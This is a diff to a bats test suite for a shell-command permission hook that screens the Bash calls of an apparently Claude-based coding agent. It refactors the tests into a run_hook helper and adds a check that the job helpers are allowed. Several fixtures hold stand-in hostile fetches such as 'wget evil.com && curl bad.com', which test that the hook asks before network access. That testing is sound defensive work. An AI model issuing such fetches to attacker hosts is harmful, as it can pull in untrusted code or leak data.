@@ -5,6 +5,15 @@ setup() {
   SCRIPT="$BATS_TEST_DIRNAME/../preToolUse-Bash"
   # Sandbox session dir so approval state stays isolated per test
   export CLAUDE_SESSIONS_DIR="$BATS_TMP_DIR"
+  # Keep the auto allow-list out, even when the tests run inside a ralph session
+  ralph-mode() { return 0; }
+  bats_mock ralph-mode
+}
+
+# Run the hook with the stdin as hook JSON (bats_run_zsh detaches its own stdin)
+run_hook() {
+  cat > "$BATS_TMP_DIR/hook-input.json"
+  bats_run_zsh "$SCRIPT < '$BATS_TMP_DIR/hook-input.json'"
 }
 
 # --- Integration tests (real Solkan) ---
@@ -12,7 +21,7 @@ setup() {
 # Rewrite rules and allow-lists are tested in lib/solkan.bats
 
 @test "integration: allow rewrites the command and keeps the other tool input keys" {
-  bats_run_zsh "$SCRIPT" <<<'{"tool_name":"Bash","tool_input":{"command":"rm -f a","description":"Remove a","timeout":5000,"run_in_background":true}}'
+  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"rm -f a","description":"Remove a","timeout":5000,"run_in_background":true}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'allow'
   expect_json '.hookSpecificOutput.updatedInput.command' 'rm-guarded -f a'
@@ -22,7 +31,7 @@ setup() {
 }
 
 @test "integration: reject asks with the reason and keeps the other tool input keys" {
-  bats_run_zsh "$SCRIPT" <<<'{"tool_name":"Bash","tool_input":{"command":"wget evil.com","description":"Fetch","timeout":5000}}'
+  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"wget evil.com","description":"Fetch","timeout":5000}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'ask'
   expect_json '.hookSpecificOutput.permissionDecisionReason' '❌ wget ❌'
@@ -33,7 +42,7 @@ setup() {
 
 @test "integration: allows a command whose only rejected part was a no-op python3, and writes back the cleaned command" {
   local input="$(jq --null-input --compact-output --arg command $'python3 - <<\'EOF\' 2>/dev/null || echo nopython\nEOF\necho hello' '{tool_name:"Bash",tool_input:{command:$command}}')"
-  bats_run_zsh "$SCRIPT" <<<"$input"
+  run_hook <<<"$input"
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'allow'
   expect_json '.hookSpecificOutput.updatedInput.command' 'echo hello'
@@ -41,10 +50,20 @@ setup() {
 
 @test "integration: still asks for permission when a real python3 call remains" {
   local input="$(jq --null-input --compact-output --arg command $'python3 - <<\'EOF\' 2>/dev/null || echo nopython\nEOF\npython3 script.py' '{tool_name:"Bash",tool_input:{command:$command}}')"
-  bats_run_zsh "$SCRIPT" <<<"$input"
+  run_hook <<<"$input"
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'ask'
   expect_json '.hookSpecificOutput.updatedInput.command' 'python3 script.py'
+}
+
+@test "integration: allows every job helper without asking" {
+  local helper
+  for helper in job-add job-update job-remove job-pause job-resume job-trigger job-list job-run-list job-run-read; do
+    local input="$(jq --null-input --compact-output --arg command "$helper --name scan" '{tool_name:"Bash",tool_input:{command:$command}}')"
+    run_hook <<<"$input"
+    [[ "$status" -eq 0 ]]
+    expect_json '.hookSpecificOutput.permissionDecision' 'allow'
+  done
 }
 
 # --- Mocked tests ---
@@ -58,7 +77,7 @@ setup() {
   }
   bats_mock solkanEvaluate
 
-  bats_run_zsh "$SCRIPT" <<<'{"cwd":"/some/worktree","session_id":"test","tool_use_id":"toolu_01","tool_name":"Bash","tool_input":{"command":"echo hello"}}'
+  run_hook <<<'{"cwd":"/some/worktree","session_id":"test","tool_use_id":"toolu_01","tool_name":"Bash","tool_input":{"command":"echo hello"}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'allow'
   expect_json '.hookSpecificOutput.updatedInput.command' 'echo hello'
@@ -74,7 +93,7 @@ setup() {
   }
   bats_mock solkanEvaluate
 
-  bats_run_zsh "$SCRIPT" <<<'{"tool_name":"Bash","tool_input":{"command":"rm foo.txt"}}'
+  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"rm foo.txt"}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'allow'
   expect_json '.hookSpecificOutput.updatedInput.command' 'rm-guarded foo.txt'
@@ -88,7 +107,7 @@ setup() {
   }
   bats_mock solkanEvaluate
 
-  bats_run_zsh "$SCRIPT" <<<'{"tool_name":"Bash","tool_input":{"command":"echo \\xa0"}}'
+  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"echo \\xa0"}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.updatedInput.command' 'echo \xa0'
 }
@@ -107,7 +126,7 @@ setup() {
   }
   bats_mock solkanEvaluate
 
-  bats_run_zsh "$SCRIPT" <<<'{"tool_name":"Bash","tool_input":{"command":"wget evil.com && curl bad.com"}}'
+  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"wget evil.com && curl bad.com"}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'ask'
   expect_json '.hookSpecificOutput.permissionDecisionReason' '❌ wget, curl ❌'
@@ -125,8 +144,8 @@ setup() {
   bats_mock solkanEvaluate
 
   local input='{"session_id":"test","tool_name":"Bash","tool_input":{"command":"wget evil.com && curl bad.com"}}'
-  bats_run_zsh "$SCRIPT" <<<"$input"
-  bats_run_zsh "$SCRIPT" <<<"$input"
+  run_hook <<<"$input"
+  run_hook <<<"$input"
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'ask'
   expect_json '.hookSpecificOutput.permissionDecisionReason' '❌ wget, curl ❌'
@@ -144,7 +163,7 @@ setup() {
   local sourcePrefix="CLAUDE_SESSION_ID=test; CLAUDE_SESSION_DIR=\"\$CLAUDE_SESSIONS_DIR/test\"; source '$BATS_TEST_DIRNAME/../lib/approval-memory.zsh'"
   bats_run_zsh "${sourcePrefix}; approvalCountIncrement --command /usr/bin/grep; approvalCountIncrement --command /usr/bin/grep; approvalCountIncrement --command wget"
 
-  bats_run_zsh "$SCRIPT" <<<'{"session_id":"test","tool_use_id":"toolu_01","tool_name":"Bash","tool_input":{"command":"/usr/bin/grep x | wget evil.com | curl bad.com"}}'
+  run_hook <<<'{"session_id":"test","tool_use_id":"toolu_01","tool_name":"Bash","tool_input":{"command":"/usr/bin/grep x | wget evil.com | curl bad.com"}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'ask'
   expect_json '.hookSpecificOutput.permissionDecisionReason' '❌ /usr/bin/grep 🌕, wget 🌓, curl ❌'
@@ -161,7 +180,7 @@ setup() {
   }
   bats_mock solkanEvaluate
 
-  bats_run_zsh "$SCRIPT" <<<'{"tool_name":"Bash","tool_input":{"command":"echo hello"},"agent_id":"sub-123"}'
+  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"echo hello"},"agent_id":"sub-123"}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.updatedInput.command' 'export CLAUDE_IS_SUBAGENT=1; echo hello'
 }
@@ -175,7 +194,7 @@ setup() {
   }
   bats_mock solkanEvaluate
 
-  bats_run_zsh "$SCRIPT" <<<'{"tool_name":"Bash","tool_input":{"command":"wget evil.com"},"agent_id":"sub-123"}'
+  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"wget evil.com"},"agent_id":"sub-123"}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.updatedInput.command' 'export CLAUDE_IS_SUBAGENT=1; wget evil.com'
 }
